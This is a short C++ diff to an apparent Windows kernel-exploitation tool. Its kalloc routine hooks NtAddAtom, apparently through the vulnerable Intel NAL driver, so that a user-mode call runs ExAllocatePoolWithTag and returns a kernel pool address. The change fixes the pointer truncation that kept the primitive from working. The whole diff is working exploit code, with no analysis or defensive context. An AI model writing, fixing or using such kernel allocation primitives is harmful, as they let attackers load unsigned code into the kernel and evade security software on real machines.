@@ -336,23 +336,21 @@ std::uintptr_t IntelNalPrimitive::kalloc(std::size_t size) {
 #ifdef _WIN32
     if (!hook_atom(alloc_pool_)) return 0;
 
-    using NtAddAtom_t = NTSTATUS(NTAPI*)(PVOID, ULONG, PUSHORT);
-    auto NtAddAtom = reinterpret_cast<NtAddAtom_t>(
+    // Return type must be uint64_t — NtAddAtom normally returns NTSTATUS (32-bit)
+    // which would truncate the kernel pointer from ExAllocatePoolWithTag.
+    using Fn64 = std::uint64_t(NTAPI*)(PVOID, ULONG, PUSHORT);
+    auto fn = reinterpret_cast<Fn64>(
         GetProcAddress(GetModuleHandleW(L"ntdll.dll"), "NtAddAtom"));
-    if (!NtAddAtom) { unhook_atom(); return 0; }
+    if (!fn) { unhook_atom(); return 0; }
 
-    // ExAllocatePoolWithTag(NonPagedPool=0, size, 'WZES')
-    // NtAddAtom(atom_name=arg1, atom_name_length=arg2, atom=arg3)
-    // Maps to: ExAllocatePoolWithTag(0, size, tag)
     constexpr ULONG Tag = 0x5345'5A57;
-    auto result = NtAddAtom(nullptr, static_cast<ULONG>(size),
-                            reinterpret_cast<PUSHORT>(static_cast<std::uintptr_t>(Tag)));
+    auto addr = fn(nullptr, static_cast<ULONG>(size),
+                   reinterpret_cast<PUSHORT>(static_cast<std::uintptr_t>(Tag)));
 
     unhook_atom();
 
-    auto addr = static_cast<std::uintptr_t>(result);
     if (addr < 0xFFFF'0000'0000'0000ULL) return 0;
-    return addr;
+    return static_cast<std::uintptr_t>(addr);
 #else
     return 0;
 #endif
